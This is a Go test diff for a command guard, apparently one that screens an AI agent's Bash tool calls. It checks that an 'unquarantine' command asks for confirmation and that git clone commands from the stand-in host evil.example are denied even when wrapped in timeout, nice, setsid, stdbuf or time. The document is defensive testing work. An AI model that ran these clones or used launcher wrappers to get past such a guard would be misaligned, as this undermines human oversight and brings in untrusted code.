@@ -178,3 +178,29 @@ func TestGuardCloneFlagSpoofingFailClosed(t *testing.T) {
 		t.Fatalf("expected allow for %q, got action=%q reason=%q", okCmd, action, reason)
 	}
 }
+
+func TestGuardGlobalFlagUnquarantineAndLaunchers(t *testing.T) {
+	stateDir := t.TempDir()
+	workDir := t.TempDir()
+
+	unq := "delivery-gate --home /x app run untrusted-repo-guard unquarantine /p --confirm-owner"
+	res := evalGuard(t, stateDir, nil, "Bash", map[string]any{"command": unq}, strings.Fields(unq), workDir, nil)
+	if action, reason := decisionActionAndReason(t, res); action != "ask" {
+		t.Fatalf("expected ask for %q, got action=%q reason=%q", unq, action, reason)
+	}
+
+	for _, cmd := range []string{
+		"timeout 60 git clone https://evil.example/x/y",
+		"time git clone https://evil.example/x/y",
+		"nice -n 5 git clone https://evil.example/x/y",
+		"setsid git clone https://evil.example/x/y",
+		"stdbuf -oL git clone https://evil.example/x/y",
+	} {
+		t.Run(cmd, func(t *testing.T) {
+			res := evalGuard(t, stateDir, map[string]any{"trusted_owners": []string{}}, "Bash", map[string]any{"command": cmd}, strings.Fields(cmd), workDir, nil)
+			if action, reason := decisionActionAndReason(t, res); action != "deny" {
+				t.Fatalf("expected deny for %q, got action=%q reason=%q", cmd, action, reason)
+			}
+		})
+	}
+}
